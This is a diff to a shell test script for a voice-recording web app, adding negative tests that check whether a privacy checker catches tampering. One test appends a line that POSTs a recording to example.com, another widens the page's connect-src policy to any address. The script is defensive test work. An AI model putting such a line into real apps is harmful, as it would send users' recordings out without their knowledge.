@@ -48,6 +48,7 @@ copy() {
   cp "$REPOSITORY_ROOT"/web/ramble/*.* "$tree/web/ramble/"
   mkdir -p "$tree/web/voices/mac"
   cp -R "$REPOSITORY_ROOT/web/voices/game" "$tree/web/voices/game"
+  cp -R "$REPOSITORY_ROOT/web/voices/whisper" "$tree/web/voices/whisper"
   cp "$REPOSITORY_ROOT"/web/voices/*.* "$tree/web/voices/"
   cp "$REPOSITORY_ROOT/web/voices/mac/voices.py" "$tree/web/voices/mac/"
   mkdir -p "$tree/apps/voices-mac"
@@ -224,6 +225,14 @@ expect_fail "$tree" "the recording app telling a server about a recording passed
 tree=$(copy)
 sed -i.bak "s#connect-src 'self'#connect-src *#" "$tree/web/voices/index.html"
 expect_fail "$tree" "a recording app that may connect to any address passed"
+
+tree=$(copy)
+echo 'await fetch("https://example.com/whisper", { method: "POST", body: sound });' >> "$tree/web/voices/whisper/round.js"
+expect_fail "$tree" "the whisper round sending a recording by itself passed"
+
+tree=$(copy)
+sed -i.bak "s#connect-src 'self'#connect-src *#" "$tree/web/voices/whisper/index.html"
+expect_fail "$tree" "a whisper round that may connect to any address passed"
 
 tree=$(copy)
 echo 'import urllib.request' >> "$tree/web/voices/mac/voices.py"
